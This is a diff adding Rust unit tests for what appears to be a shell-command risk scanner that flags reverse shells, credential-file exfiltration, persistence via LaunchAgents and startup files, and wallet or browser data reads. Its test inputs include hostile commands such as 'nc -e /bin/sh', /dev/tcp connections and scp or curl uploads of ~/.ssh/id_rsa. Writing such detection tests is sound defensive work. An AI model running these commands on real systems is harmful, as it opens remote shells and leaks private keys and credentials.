@@ -120,3 +120,237 @@ fn every_program_option_of_netcat_is_reported() {
         assert!(ids(input).contains(&"reverse-shell"), "{input}");
     }
 }
+
+#[test]
+fn startup_file_writes_are_a_note() {
+    for input in ["echo x >> ~/.zprofile", "echo x | tee -a ~/.zshenv"] {
+        assert!(ids(input).contains(&"startup-file"), "{input}");
+        assert_eq!(check(input).risk(), "Inconclusive", "{input}");
+    }
+}
+
+#[test]
+fn a_key_named_as_an_identity_or_a_public_key_is_not_a_credential_file() {
+    for input in [
+        "scp -i ~/.ssh/id_rsa notes.txt host:",
+        "scp -i \"$HOME/.ssh/id_rsa\" notes.txt host:",
+        "rsync -e \"ssh -i ~/.ssh/id_rsa\" notes.txt host:",
+        "cat ~/.ssh/id_ed25519.pub",
+        "cat \"$HOME/.ssh/id_ed25519.pub\"",
+    ] {
+        assert!(!ids(input).contains(&"credential-files"), "{input}");
+    }
+    assert!(!ids("scp -ri ~/.ssh/id_rsa dir host:").contains(&"credential-files"));
+    // The last letter here belongs to the value of `-o`.
+    for input in [
+        "scp -i key ~/.ssh/id_rsa host:",
+        "scp -oUser=pi ~/.ssh/id_rsa host:",
+    ] {
+        assert!(ids(input).contains(&"credential-files"), "{input}");
+    }
+}
+
+#[test]
+fn input_redirects_name_no_write() {
+    for input in ["cat < ~/.zshrc", "cat < /Library/LaunchAgents/a.plist"] {
+        let found = ids(input);
+        assert!(!found.contains(&"startup-file"), "{input}");
+        assert!(!found.contains(&"launch-path"), "{input}");
+    }
+}
+
+#[test]
+fn every_output_redirect_and_socket_spelling_is_read() {
+    for input in [
+        "echo x >| /Library/LaunchAgents/a.plist",
+        "echo x &>> \"$HOME\"/Library/LaunchAgents/a.plist",
+        "{ echo x; } > ~/Library/Launch\\Agents/a.plist",
+        "bash -c 'echo x > /Library/LaunchDaemons/a.plist'",
+    ] {
+        assert!(ids(input).contains(&"launch-path"), "{input}");
+    }
+    for input in [
+        "cat < /dev/tcp/192.0.2.1/80",
+        "echo x > \"/dev/udp/192.0.2.1/53\"",
+        "ls\nexec 3<> /dev/udp/192.0.2.1/53",
+        "exec 3<>\"/dev/tcp/$IP/4444\"",
+    ] {
+        assert!(ids(input).contains(&"reverse-shell"), "{input}");
+    }
+}
+
+/// About 128 KiB of `<>` between a high-risk line and a line that does not
+/// parse must not use up the time the scan has.
+/// The limit sits under the scan's two-second deadline, which would end a slow search and hide it.
+fn many_operators_stay_quick(filler: &str) {
+    let input = format!("nc -e /bin/sh 192.0.2.1 4444\n{filler}\necho )");
+    let started = std::time::Instant::now();
+    let report = check(&input);
+    let elapsed = started.elapsed();
+    eprintln!("{} bytes of operators, {elapsed:?}", input.len());
+    assert!(
+        elapsed < std::time::Duration::from_millis(1500),
+        "operators took {elapsed:?}"
+    );
+    assert!(report.findings.iter().any(|f| f.id == "reverse-shell"));
+    assert_eq!(report.code(), 11);
+}
+
+#[test]
+fn a_comment_full_of_operators_is_read_quickly() {
+    many_operators_stay_quick(&format!("# {}", "<>".repeat(64_000)));
+}
+
+#[test]
+fn a_string_full_of_operators_is_read_quickly() {
+    many_operators_stay_quick(&format!("echo \"{}\"", "<>".repeat(64_000)));
+}
+
+#[test]
+fn the_identity_option_of_rsync_is_read_as_getopt_reads_it() {
+    for input in [
+        "rsync -T/tmp/cache ~/.ssh/id_rsa host:",
+        "rsync -essh ~/.ssh/id_rsa host:",
+        "rsync -Te ~/.ssh/id_rsa host:",
+        "rsync -f-e ~/.ssh/id_rsa host:",
+    ] {
+        assert!(ids(input).contains(&"credential-files"), "{input}");
+    }
+    let input = "rsync -ave \"ssh -i ~/.ssh/id_rsa\" a host:";
+    assert!(!ids(input).contains(&"credential-files"), "{input}");
+    let input = "rsync -ave ~/.ssh/id_rsa a host:";
+    assert!(!ids(input).contains(&"credential-files"), "{input}");
+}
+
+#[test]
+fn a_credential_path_that_is_written_to_is_not_flagged() {
+    for input in [
+        "sudo cp -i /etc/kubernetes/admin.conf $HOME/.kube/config",
+        "cp backup ~/.aws/credentials",
+        "cp backup ~/.aws/credentials -v",
+        "scp host:kube.conf ~/.kube/config",
+        "mv backup ~/.netrc",
+        "rsync -e ssh host:key ~/.ssh/id_rsa",
+        "ditto backup ~/.ssh/id_rsa",
+    ] {
+        assert!(!ids(input).contains(&"credential-files"), "{input}");
+    }
+    for input in [
+        "cp ~/.ssh/id_rsa /tmp/k",
+        "mv ~/.ssh/id_rsa /tmp/k",
+        "scp ~/.ssh/id_rsa host:",
+        "rsync -e ssh ~/.ssh/id_rsa host:",
+        "ditto ~/.ssh/id_rsa /tmp/k",
+        "cp ~/.ssh/id_rsa",
+        "tar czf /tmp/k.tgz ~/.ssh/id_rsa",
+    ] {
+        assert!(ids(input).contains(&"credential-files"), "{input}");
+    }
+}
+
+#[test]
+fn every_file_argument_is_read_for_the_privacy_database() {
+    let database = "\"$HOME/Library/Application Support/com.apple.TCC/TCC.db\"";
+    for input in [
+        format!("rsync -e ssh {database} host:"),
+        format!("rsync -e {database} host:"),
+        format!("cp /tmp/x {database}"),
+        format!("scp -i {database} host:"),
+    ] {
+        assert!(ids(&input).contains(&"privacy-permissions"), "{input}");
+    }
+}
+
+#[test]
+fn every_credential_pattern_matches_absolute_or_relative() {
+    for input in [
+        "cat .ssh/id_rsa",
+        "cat .aws/credentials",
+        "cat .kube/config",
+        "cat ~/.kube/config",
+        "cat .netrc",
+        "cat ~/.gnupg/secring.gpg",
+        "cat .gnupg/secring.gpg",
+        "cat ~/.gnupg/private-keys-v1.d/x.key",
+        "cat ~/.config/gcloud/credentials.db",
+        "cat .config/gcloud/access_tokens.db",
+        "cat ~/.config/gcloud/application_default_credentials.json",
+        "cat ./Library/Keychains/login.keychain",
+    ] {
+        assert!(ids(input).contains(&"credential-files"), "{input}");
+    }
+    let input = "cat .ssh/id_rsa.pub";
+    assert!(!ids(input).contains(&"credential-files"), "{input}");
+}
+
+#[test]
+fn a_redirect_has_one_target() {
+    // The words after the target are the command's arguments.
+    for (input, id) in [
+        ("ls 2>/dev/null ~/Library/LaunchAgents/", "launch-path"),
+        ("cat 2>/dev/null ~/.zshrc", "startup-file"),
+        ("cat 2>/dev/null /dev/tcp/192.0.2.1/4444", "reverse-shell"),
+    ] {
+        let found = ids(input);
+        assert!(!found.contains(&id), "{input}");
+        assert!(found.contains(&"partial"), "{input}");
+    }
+    assert_eq!(
+        check("ls 2>/dev/null ~/Library/LaunchAgents/").risk(),
+        "Inconclusive"
+    );
+    for (input, id) in [
+        (
+            "echo x 2>/dev/null > ~/Library/LaunchAgents/a.plist",
+            "launch-path",
+        ),
+        ("cat < /dev/tcp/192.0.2.1/4444", "reverse-shell"),
+    ] {
+        assert!(ids(input).contains(&id), "{input}");
+    }
+}
+
+#[test]
+fn an_identity_option_of_rsync_or_curl_names_no_credential_file() {
+    for input in [
+        "rsync -e \"/usr/bin/ssh -i ~/.ssh/id_rsa\" notes.txt host:",
+        "rsync -ave \"$SSH -i ~/.ssh/id_rsa\" notes.txt host:",
+        "rsync --rsh \"/usr/bin/ssh -i ~/.ssh/id_rsa\" notes.txt host:",
+        "curl --key ~/.ssh/id_rsa sftp://get.invalid/x",
+        "curl --netrc-file ~/.netrc https://get.invalid/x",
+    ] {
+        assert!(!ids(input).contains(&"credential-files"), "{input}");
+    }
+    for input in [
+        "rsync ~/.ssh/id_rsa host:",
+        "rsync -av ~/.ssh/id_rsa host:",
+        "curl -T ~/.ssh/id_rsa https://get.invalid/u",
+    ] {
+        assert!(ids(input).contains(&"credential-files"), "{input}");
+    }
+}
+
+#[test]
+fn a_redirect_keeps_partial_coverage() {
+    for input in ["echo x > /tmp/a", "echo x 2>&1", "cat < notes.txt"] {
+        assert!(ids(input).contains(&"partial"), "{input}");
+    }
+}
+
+#[test]
+fn quoted_and_escaped_paths_still_name_browser_wallet_and_startup_folders() {
+    for (input, id) in [
+        ("cat '/a/Login Data'", "browser-data"),
+        ("cat \"/a/logins.json\"", "browser-data"),
+        ("cat \"$HOME/x/wallet.dat\"", "wallet-data"),
+        ("cat ~/Electrum/wallets/\"$W\"", "wallet-data"),
+        (
+            "cat ~/Library/Application\\ Support/Exodus/exodus.wallet/seed",
+            "wallet-data",
+        ),
+        ("mv a \"$HOME/Library/LaunchAgents/\"", "launch-path"),
+        ("install a ~/Library/Launch\\Daemons/a", "launch-path"),
+    ] {
+        assert!(ids(input).contains(&id), "{input}");
+    }
+}
